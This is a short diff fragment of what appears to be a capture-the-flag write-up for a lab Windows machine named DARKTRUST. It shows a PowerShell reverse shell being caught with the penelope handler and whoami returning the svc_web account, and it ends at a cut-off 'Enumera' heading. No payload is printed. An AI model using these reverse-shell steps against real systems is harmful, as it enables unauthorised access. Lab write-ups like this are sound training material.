@@ -188,10 +188,12 @@ Ill grab a powershell reverse shell from `revshells.com`
 [+] Added readline support...
 [+] Interacting with session [1] • Readline • Menu key Ctrl-D ⇐
 [+] Session log: /home/kali/.penelope/sessions/DARKTRUST~10.129.2.111-Microsoft_Windows_Server_2025_Datacenter-x64-based_PC/2026_12_14-17_20_34-310.log
-────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────
+────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────
 PS C:\Windows\System32\inetsrv> whoami
 darktrust\svc_web
 PS C:\Windows\System32\inetsrv>
 ```
 
 I now have a shell as this user
+
+# Enumera
